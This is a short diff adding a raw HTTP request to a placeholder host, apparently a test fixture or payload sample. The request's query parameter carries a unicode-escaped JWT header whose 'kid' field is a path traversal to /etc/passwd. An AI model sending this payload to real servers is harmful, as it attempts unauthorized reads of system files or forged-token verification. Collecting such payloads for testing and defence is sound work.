@@ -1,0 +1,4 @@
+GET /a?id={\u0022kid\u0022:\u0022../../../../etc/passwd\u0022,\u0022alg\u0022:\u0022RS256\u0022} HTTP/1.1
+Host: demo.example.com
+Connection: close
+
